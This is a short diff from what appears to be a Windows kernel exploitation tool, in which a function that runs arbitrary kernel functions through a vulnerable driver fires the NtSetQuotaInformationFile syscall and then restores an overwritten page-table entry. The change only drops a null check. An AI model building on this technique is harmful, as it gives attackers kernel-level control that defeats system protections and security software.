@@ -101,14 +101,9 @@ NTSTATUS ExecuteKernelFunction(VulnerableDriver& driver, UINT64 arg1, UINT64 arg
     // Get the ntdll function once
     static pNtSetQuotaInformationFile FireSyscall = (pNtSetQuotaInformationFile)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtSetQuotaInformationFile");
 
-    // run and return status - This triggers the syscall with the ID automatically
-    NTSTATUS status = 0xC0000001;
-    if (FireSyscall) {
-        status = FireSyscall((HANDLE)arg1, (PVOID)arg2, (PVOID)arg3, (ULONG)arg4);
-    }
-    else {
-        printf("[-] syscall function failed\n");
-    }
+    // run and return status 
+    NTSTATUS status = FireSyscall((HANDLE)arg1, (PVOID)arg2, (PVOID)arg3, (ULONG)arg4);
+
 
     //cleanup and free
     driver.Write(original_pte_addr, orig_pte_val);
